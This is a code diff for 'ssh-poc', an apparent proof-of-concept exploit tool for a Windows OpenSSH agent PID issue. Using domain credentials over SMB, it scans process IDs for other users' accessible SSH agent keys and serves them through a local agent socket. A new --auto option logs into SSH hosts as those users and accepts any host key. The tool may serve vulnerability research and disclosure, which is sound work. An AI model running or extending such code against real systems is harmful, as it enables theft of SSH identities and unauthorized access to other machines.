@@ -25,33 +25,43 @@ const helpText = `ssh-poc checks and exercises the Windows OpenSSH agent PID iss
 
 Usage
   ssh-poc analyze CREDENTIAL (--host HOST | --hosts FILE) [OPTIONS]
-  ssh-poc exploit CREDENTIAL --host HOST --pid PID [OPTIONS]
+  ssh-poc exploit CREDENTIAL --host HOST --pids LIST [OPTIONS]
 
 Examples
   ssh-poc analyze 'LAB\testuser:your-password' --host labhost.example.test
   ssh-poc analyze 'LAB\testuser:your-password' --hosts hosts.txt
-  ssh-poc analyze 'LAB\testuser:your-password' --host labhost.example.test --find-users --debug
+  ssh-poc analyze 'LAB\testuser:your-password' --host labhost.example.test --find-ssh-keys
   ssh-poc analyze 'EXAMPLE.TEST\testuser:your-password' --host labhost.example.test \
     --auth kerberos --kdc dc.example.test
   KRB5CCNAME=FILE:/path/to/user.ccache ssh-poc analyze 'EXAMPLE.TEST\testuser' \
     --host labhost.example.test --auth kerberos --kdc dc.example.test
   ssh-poc exploit 'LAB\testuser:your-password' --host labhost.example.test \
-    --pid 4200
+    --pids 2500,4200
+  ssh-poc exploit 'LAB\testuser:your-password' --host labhost.example.test \
+    --pids 4200 --auto 'LAB\admin@sshserver.example.test'
 
 Analysis
   By default, open the agent pipe once using PID 4 to check remote access.
-  --find-users        Also search PIDs for accessible agent identities.
-  --scan-pids RANGE   With --find-users, search START-END in steps of four
-                      (default 4-10000).
+  --find-ssh-keys     Also search PIDs for accessible SSH agent keys.
+                      The default searches 4-10000 in steps of four.
+                      Use --pids to select different IDs or inclusive ranges.
                       User names come from accessible agent-key comments.
-                      Discovered users and exploit commands are always shown.
-                      With --debug, findings appear immediately and progress is shown
-                      every five seconds.
+                      Public keys are listed once; every observed PID is retained.
+                      One exploit command opens a socket for all discovered keys.
+                      Key comments provide unverified SSH login hints.
+                      New keys appear immediately. --debug shows PID batches and known keys.
 
 Exploit
-  --pid PID           Required Windows process ID on --host.
+  --pids LIST         Required Windows PIDs on --host; also used by analysis.
+                      Accepts 9050,10250 or 1000-1100, including mixed lists.
+                      Ranges include every integer. Valid IDs: 1-4294967295.
+                      Duplicate IDs are removed; at most 1000000 may be selected.
+                      Exploit exposes their distinct keys through one agent.
   --socket PATH       Local Unix socket path (default: a private temporary directory).
-                      Prints one SSH_AUTH_SOCK export command and serves until stopped.
+                      Prints the socket path and serves until stopped.
+  --auto USER@HOST    Open an interactive SSH session inside this binary.
+                      Optional port: USER@HOST:PORT. Accepts any SSH host key automatically.
+                      Uses --socks and --ns. The bridge closes when SSH exits.
 
 Targets (choose one)
   --host HOST         Windows SMB host providing the agent pipe.
@@ -61,7 +71,8 @@ Targets (choose one)
                       Kerberos defaults to --kdc as its DNS server.
   --socks URL         SOCKS5 proxy: socks5://[USER:PASS@]HOST:PORT or socks5h://...
                       socks5 resolves destination names here; socks5h lets the proxy resolve.
-                      SMB, Kerberos and DNS use the proxy. Kerberos/DNS use TCP.
+                      SMB, Kerberos, DNS and --auto SSH use the proxy.
+                      Kerberos and DNS use TCP.
 
 Authentication
   CREDENTIAL          Required 'DOMAIN\user:password' before the flags. Quote the whole value.
@@ -72,7 +83,7 @@ Authentication
                       Kerberos requires a hostname for --host; IP targets are rejected.
 
 Output
-  --debug             Show detailed analysis steps, errors and scan progress.
+  --debug             Show detailed analysis steps, PID batches, known keys, and errors.
                       Default output reviews each host and shows Vulnerable,
                       Not Vulnerable, or a sentence explaining the failure.
   --json              Emit one JSON object per target.
@@ -81,7 +92,7 @@ Output
                       A running agent bridge has no time limit.
   -h, --help          Show this help.
 
-  [*] In progress    [+] Success    [-] Failure
+  [*] In progress    [+] Success    [!] Known key    [-] Failure
   Exit status        0 all checks passed, 1 any check failed, 2 invalid invocation.
 `
 
@@ -90,9 +101,9 @@ type request struct {
 	NameServer, Socks                           string
 	CCache                                      string
 	PID                                         uint32
-	Socket                                      string
-	ScanStart, ScanEnd                          uint32
-	FindUsers                                   bool
+	PIDs                                        []uint32
+	Socket, Auto                                string
+	FindSSHKeys                                 bool
 }
 
 type result struct {
@@ -226,7 +237,7 @@ func probeConnected(req request, res *result, client *smb.Client, progress func(
 	if err := client.CloseFile(handle); err != nil {
 		return err
 	}
-	if !req.FindUsers {
+	if !req.FindSSHKeys {
 		res.setStage("pipe_open")
 		return nil
 	}
@@ -277,10 +288,10 @@ func run(args []string) int {
 	hostFile := options.String("hosts", "", "file with one target per line")
 	options.StringVar(&req.Auth, "auth", "ntlm", "ntlm or kerberos")
 	options.StringVar(&req.KDC, "kdc", "", "KDC hostname or IP address for Kerberos")
-	pid := options.Uint("pid", 0, "target Windows process ID")
+	pids := options.String("pids", "", "Windows PIDs and inclusive ranges, separated by commas")
 	options.StringVar(&req.Socket, "socket", "", "local Unix agent socket path")
-	options.BoolVar(&req.FindUsers, "find-users", false, "scan PIDs for accessible agent identities")
-	scanRange := options.String("scan-pids", "4-10000", "inclusive Windows PID range")
+	options.StringVar(&req.Auto, "auto", "", "open an SSH session as USER@HOST")
+	options.BoolVar(&req.FindSSHKeys, "find-ssh-keys", false, "scan PIDs for accessible agent identities")
 	timeout := options.Duration("timeout", 3*time.Minute, "timeout per target")
 	jsonOutput := options.Bool("json", false, "emit one JSON result per target")
 	debugOutput := options.Bool("debug", false, "show detailed analysis output")
@@ -314,17 +325,33 @@ func run(args []string) int {
 		errorf("[-] %v\n", err)
 		return 2
 	}
-	if exploit && (*hostFile != "" || *pid == 0 || uint64(*pid) > 0xffffffff || *jsonOutput) {
-		errorln("[-] exploit requires --host and --pid. Use terminal output.")
+	if exploit && (*hostFile != "" || *pids == "" || *jsonOutput) {
+		errorln("[-] exploit requires --host and --pids. Use terminal output.")
 		return 2
+	}
+	if exploit {
+		if err := configureExploitPIDs(&req, *pids); err != nil {
+			errorf("[-] %v\n", err)
+			return 2
+		}
 	}
 	provided := make(map[string]bool)
 	options.Visit(func(option *flag.Flag) {
 		provided[option.Name] = true
 	})
-	if err := configureAnalysis(&req, exploit, *scanRange, provided); err != nil {
+	if err := configureAnalysis(&req, exploit, *pids, provided); err != nil {
 		errorf("[-] %v\n", err)
 		return 2
+	}
+	if provided["auto"] {
+		if !exploit {
+			errorln("[-] --auto is only available with exploit.")
+			return 2
+		}
+		if err := validateAutoTarget(req.Auto); err != nil {
+			errorf("[-] %v\n", err)
+			return 2
+		}
 	}
 	account, password, _ := strings.Cut(credential, ":")
 	domain, username, hasDomain := strings.Cut(account, `\`)
@@ -346,7 +373,6 @@ func run(args []string) int {
 		}
 	}
 	if exploit {
-		req.PID = uint32(*pid)
 		var deadlineMu sync.Mutex
 		bridgeStarted := false
 		deadline := time.AfterFunc(*timeout, func() {
@@ -355,7 +381,7 @@ func run(args []string) int {
 			if bridgeStarted {
 				return
 			}
-			errorf("[-] Agent bridge startup exceeded %s.\n", *timeout)
+			errorf("[-] Error: Agent bridge startup exceeded %s.\n", *timeout)
 			os.Exit(1)
 		})
 		defer deadline.Stop()
@@ -366,7 +392,7 @@ func run(args []string) int {
 			deadline.Stop()
 		}
 		if err := exploitAgent(req, *debugOutput, onBridgeStarted); err != nil {
-			errorf("[-] %v\n", err)
+			errorf("[-] Error: %v\n", err)
 			return 1
 		}
 		return 0
@@ -394,7 +420,7 @@ func run(args []string) int {
 			}
 			printReview(req)
 		}
-		res := runTarget(executable, req, *timeout, *debugOutput && !*jsonOutput)
+		res := runTarget(executable, req, *timeout, *debugOutput && !*jsonOutput, req.FindSSHKeys && !*jsonOutput)
 		res.Outcome = analysisOutcome(res)
 		if *jsonOutput {
 			if err := json.NewEncoder(os.Stdout).Encode(res); err != nil {
@@ -404,11 +430,15 @@ func run(args []string) int {
 			if *debugOutput {
 				printResult(res)
 			}
-			statusln(vulnerabilityResult(res))
+			if !req.FindSSHKeys || !res.PipeAccessible {
+				statusln(vulnerabilityResult(res))
+			} else if res.Status == "opened" && len(res.Users) == 0 {
+				statusln("[*] No SSH agent keys were found in the scanned PID range. The agent may have no keys loaded. Specify `--pids` to scan a different range.")
+			}
 			if res.PipeAccessible && res.Status != "opened" {
 				statusln(failureResult(res))
 			}
-			printVulnerableUsers(req, res.Users, credential, os.Args[0], *timeout, provided)
+			printAccessibleKeys(req, res.Users, credential, os.Args[0], *timeout, provided)
 		}
 		if res.Status != "opened" {
 			exit = 1
@@ -449,7 +479,7 @@ type probeEvent struct {
 	Result   *result
 }
 
-func runTarget(executable string, req request, timeout time.Duration, progress bool) result {
+func runTarget(executable string, req request, timeout time.Duration, progress, scanProgress bool) result {
 	res := result{Host: displayHost(req.Host), Auth: req.Auth, Pipe: pipeName, Stage: "worker_start", Status: "failed"}
 	ctx, cancel := context.WithTimeout(context.Background(), timeout)
 	defer cancel()
@@ -474,8 +504,8 @@ func runTarget(executable string, req request, timeout time.Duration, progress b
 	}
 	decoder := json.NewDecoder(output)
 	var report *result
-	seen := map[string]bool{}
-	lastScanReport := time.Now()
+	var lastBatchDone uint64
+	batchAnnounced := false
 	for {
 		var event probeEvent
 		if err = decoder.Decode(&event); err != nil {
@@ -487,26 +517,25 @@ func runTarget(executable string, req request, timeout time.Duration, progress b
 		if event.Progress == "pipe_opened" {
 			res.PipeAccessible = true
 		}
-		if event.Progress != "" && progress {
-			printProgress(event.Progress)
+		if event.Progress != "" && (progress || scanProgress && event.Progress == "accessible_users") {
+			if event.Progress == "accessible_users" {
+				statusf("[*] Sending SSH2_AGENTC_REQUEST_IDENTITIES to %s for %s\n", pipeName, pidSelectionLabel(req.PIDs))
+			} else {
+				printProgress(event.Progress)
+			}
 		}
 		if update := event.Scan; update != nil {
 			res.Users, res.Scanned, res.Total = update.Users, update.Done, update.Total
-			if progress {
-				if update.Done == 0 || update.Done == update.Total || time.Since(lastScanReport) >= 5*time.Second {
-					statusf("[*] PID scan %d/%d", update.Done, update.Total)
-					if update.Done != 0 {
-						fmt.Printf(" (last PID %d)", update.PID)
-					}
-					fmt.Println()
-					lastScanReport = time.Now()
+			if scanProgress {
+				if len(update.Found) != 0 {
+					statusf("[+] %s\n", impersonationResult(update.PID, update.Found))
 				}
-				for _, user := range update.Users {
-					name := strings.ToLower(user.Name)
-					if !seen[name] {
-						statusf("[+] %s\n", impersonationResult(user))
-						seen[name] = true
-					}
+				if progress && update.KnownKeys > 0 {
+					statusf("[!] %s\n", duplicateKeysResult(update.PID, update.KnownKeys))
+				}
+				if batch, ok := nextPIDBatch(req, *update); progress && ok && (!batchAnnounced || lastBatchDone != update.Done) {
+					statusf("[*] Attempting %s\n", batch)
+					lastBatchDone, batchAnnounced = update.Done, true
 				}
 			}
 		}
@@ -538,9 +567,6 @@ func markTimeout(res *result, timeout time.Duration) {
 
 func printResult(res result) {
 	if res.Status == "opened" {
-		if res.Stage == "accessible_users" && len(res.Users) == 0 {
-			statusln("[-] No accessible agent users found")
-		}
 		return
 	}
 	switch res.Stage {
